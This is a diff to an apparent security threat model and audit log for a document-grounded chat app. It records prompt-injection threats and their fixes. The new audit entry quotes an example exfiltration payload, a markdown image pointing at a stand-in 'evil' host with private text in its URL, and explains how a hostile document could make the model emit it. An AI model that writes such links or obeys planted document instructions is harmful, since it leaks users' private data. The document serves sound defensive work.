@@ -67,6 +67,7 @@ Python tests live in `intelligence/tests/security/` (shared test DB, fake embedd
 | A2 makes the model cite a label that does not exist | Every cited label is checked against the stored bundle of this turn; unknown labels render as invalid and are `INVALID_CITATION`, never sent to the verifier | 9 | `test_injected_quotes_cannot_flip_a_claim_status`, `adversarial-injection.test.tsx::a forged citation never becomes a valid one` |
 | A2 flips a claim to VERIFIED | `VERIFIED` is produced in one function from deterministic checks AND a verdict enum; quotes and claims are defused and flattened in the verifier prompt; statuses shown by the UI come only from the service | 9, 13 | `test_injected_quotes_cannot_flip_a_claim_status`, `test_the_verifier_prompt_keeps_every_quote_inside_its_own_data_markers`, `test_claim_text_cannot_forge_extra_claims_or_markers_in_the_prompt`, TS `claim statuses come from the service only`, existing `test_verify.py` |
 | A2 hides NUL bytes or corrupt files to wedge ingestion | Parsers strip NUL; corrupt files become permanent `INVALID_DOCUMENT`, not retried | - | `test_hostile_documents_parse.py`, `test_logs_canary.py::test_corrupt_documents_fail_without_leaking_text_to_logs_or_job_rows` |
+| A2 makes the answer load a remote image whose URL carries private text (no click needed) | Images in an answer are never rendered, only their alt text; raw HTML stays text. The CSP `img-src` list would also stop it but is report-only (R17) | 13 | `answer-images.test.tsx` |
 | A4 reads logs | Only error classes, codes, counts and ids are logged; no query, quote, claim or exception message that can echo input | 13 | `test_logs_canary.py` (retrieve ok / embedding failure / rerank degrade, ingest step, `/ingest/source`, corrupt documents, provider errors that echo the text, evidence open, verify ok / error / timeout, purge), `log-capture.test.ts` |
 | A5 sends a hostile verdict or status | Verdicts parsed against an enum and the indexes asked about; unknown statuses become `UNVERIFIED` in the UI parser | 9 | `test_verify.py`, TS `an unknown or injected status string is never shown as a status` |
 
@@ -85,6 +86,12 @@ Python tests live in `intelligence/tests/security/` (shared test DB, fake embedd
 3. **Chat accepted a forged transcript of any size.** The client could end the transcript with an assistant turn, inject system turns or send unbounded history. `/api/chat` now requires the last message to be a user turn (400), caps it at 16,000 characters (413), and keeps only user and assistant turns within 40 messages and 60,000 characters (`lib/chat/bound-history.ts`).
 4. **No security headers.** Every response now carries `nosniff`, `X-Frame-Options: SAMEORIGIN`, `frame-ancestors 'self'`, a referrer policy, a permissions policy and HSTS, and `X-Powered-By` is off (`next.config.ts`). `SAMEORIGIN`, not `DENY`, because the file viewer iframes `/api/files/[id]/view`.
 5. **Vulnerable dependencies.** `npm audit --omit=dev` went from 3 critical and 29 high to 0 critical and 3 high: `next` 16.1.6 → 16.5.1 (request smuggling in rewrites, which `/api/py/*` uses), `@clerk/nextjs` → 6.39.12 (middleware bypass), `drizzle-orm` → 0.45.4, `dompurify` → 3.5.1 and the in-range transitive fixes. The unused `ansi-to-react` and the stale `bun.lock` (npm is the installer in CI and on Vercel) were removed.
+
+### 5b. Final audit (2026-12-23)
+
+1. **An answer could send private text to another server without a click.** Markdown images in an answer were rendered, so a hostile document could make the model write `![](https://evil/?d=<text>)` and the browser would fetch it at once. The CSP did not stop it, because script and image restrictions are report-only. Answers no longer render images.
+2. **The first question of a chat travelled in the URL** (`/chat/<id>?q=...`), so it reached server logs and browser history. It is now handed over in session storage.
+3. **The CI workflow ran with the default token scope.** It now has `permissions: contents: read`.
 
 ## 6. Residual risks (accepted or open)
 
@@ -108,7 +115,7 @@ Python tests live in `intelligence/tests/security/` (shared test DB, fake embedd
 | R16 | **The proxy skips `auth.protect()` for any POST with a `next-action` header, `/api/*` included.** Every route handler checks auth itself (the IDOR sweep pins this), so it is a lost layer, not a bypass | Done 2026-12-19: the skip now applies only to non-`/api/` and non-`/trpc` paths, so a `next-action` POST to `/api/*` goes through the normal public-route / `auth.protect()` logic. Tests: `__tests__/security/proxy-access.test.ts` |
 | R17 | Script restrictions remain report-only. Framing is enforced. | Enable SCRIBE_NONCE_PREVIEW=true on isolated Vercel Preview to test per-request nonces. Check the browser console during sign-in, upload, theme changes and sandbox checkout. Revisit enforcement after these checks. |
 | R18 | **Deferred dependency advisories (found 2026-12-16, revisit by 2027-03-16).** The legacy Supermemory integration now uses tools 3.3.2 with namespace and conversation ID. Verify it with the provider before opting in. Other previously recorded items follow. `csv-parse` (moderate, `columns` path): `lib/ingestion/extract.ts` does not pass `columns`. `drizzle-kit`, `@esbuild-kit/*`, `esbuild` (moderate): dev tooling. `@hono/node-server`, `mermaid`, `katex` (low or moderate, no in-range fix) | Review remaining dependencies at upgrade time |
-| R19 | **CI workflow hardening.** Actions are pinned to tags, not SHAs, and the workflow has no `permissions:` block (default token scope) | Pin to SHAs and set `permissions: contents: read` |
+| R19 | **CI workflow hardening.** Actions are pinned to tags, not SHAs. The token scope is `contents: read` since 2026-12-23 | Pin to SHAs |
 
 ## 7. Not covered
 
